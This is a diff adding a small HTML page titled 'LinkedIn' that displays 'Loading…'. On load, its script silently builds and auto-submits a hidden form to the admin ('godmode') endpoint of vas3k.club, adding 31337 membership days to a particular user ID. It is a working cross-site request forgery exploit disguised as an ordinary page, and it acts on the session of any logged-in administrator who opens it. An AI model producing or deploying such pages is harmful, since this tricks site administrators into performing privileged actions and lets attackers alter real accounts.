@@ -1,0 +1,27 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>LinkedIn</title>
+</head>
+<body>
+Loading…
+<script>
+  const TARGET  = "https://vas3k.club";
+  const USER_ID = "7493a151-104d-49a5-ad68-2b787c383ad7";
+  const DAYS    = "31337";
+  const form = document.createElement("form");
+  form.method = "POST";
+  form.action = TARGET + "/godmode/users/" + USER_ID + "/action/prolong/";
+  const input = document.createElement("input");
+  input.type = "hidden";
+  input.name = "add_membership_days";
+  input.value = DAYS;
+  form.appendChild(input);
+  document.body.appendChild(form);
+  form.submit();
+</script>
+
+</body>
+</html>
